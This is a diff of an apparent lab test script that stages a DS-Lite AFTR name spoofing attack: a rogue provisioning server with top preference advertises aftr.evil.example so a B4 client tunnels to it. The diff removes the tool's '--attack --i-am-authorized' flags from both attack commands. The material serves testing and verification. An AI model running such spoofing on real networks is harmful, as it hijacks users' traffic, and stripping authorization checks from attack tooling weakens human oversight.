@@ -71,7 +71,7 @@ echo "== attack: dslite-aftr-name-spoof (Preference 255 + forged aftr.evil.examp
 on b4 sh -c "ip -6 tunnel del dslite0 2>/dev/null; true"
 # legit server still answering (pref 100); start the rogue server (pref 255) alongside it.
 onbg provisioner python3 /opt/lab/legit_prov.py -i eth1 --aftr-name aftr.real.example --preference 100 --timeout 20
-onbg attacker $PT dslite aftr-name-spoof --attack --i-am-authorized --target "$ACCESS" -i eth1 \
+onbg attacker $PT dslite aftr-name-spoof --target "$ACCESS" -i eth1 \
      --aftr-name aftr.evil.example -c 0 --timeout 20
 sleep 1
 on b4 python3 /opt/lab/b4_provision.py -i eth1 --local "$B4_V6" --dev dslite0 --window 5 2>&1 | sed 's/^/    /'
@@ -103,7 +103,7 @@ onsh attacker "rm -rf /tmp/ptself; mkdir -p /tmp/ptself"
 on b4 sh -c "ip -6 tunnel del dslite0 2>/dev/null; true"
 onbg provisioner python3 /opt/lab/legit_prov.py -i eth1 --aftr-name aftr.real.example --preference 100 --timeout 25
 # the attack runs WITH its P0 verify observer + Markdown report writer (-o dir)
-onbg attacker $PT dslite aftr-name-spoof --attack --i-am-authorized --target "$ACCESS" -i eth1 \
+onbg attacker $PT dslite aftr-name-spoof --target "$ACCESS" -i eth1 \
      --aftr-name aftr.evil.example --timeout 15 --verify-window 8 --report md -o /tmp/ptself
 sleep 1
 on b4 python3 /opt/lab/b4_provision.py -i eth1 --local "$B4_V6" --dev dslite0 --window 5 2>&1 | sed 's/^/    /'
